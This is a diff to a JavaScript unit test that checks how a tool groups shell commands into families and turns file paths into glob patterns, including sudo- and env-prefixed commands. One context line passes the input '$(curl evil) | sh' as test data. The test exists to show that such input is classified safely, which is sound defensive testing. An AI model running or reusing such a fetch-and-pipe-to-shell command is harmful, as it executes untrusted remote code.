@@ -72,6 +72,8 @@ test("command family: program name only", () => {
   assert.equal(TE.commandFamily("npx vitest run"), "vitest");
   assert.equal(TE.commandFamily("$(curl evil) | sh"), "other");
   assert.equal(TE.commandFamily("   "), null);
+  for (const c of ["sudo -u alice npm test", "env -u SECRET node x", "nice -n 10 make"]) assert.equal(TE.commandFamily(c), "other", c);
+  assert.equal(TE.pathGlob("/home/bob/merger-plan/notes.md", "/w/app"), "<outside>/*.md");
   assert.equal(TE.pathGlob("/w/app/a/b.MJS", "/w/app"), "a/*.mjs");
   assert.equal(TE.pathGlob("/w/app/README", "/w/app"), "*");
 });
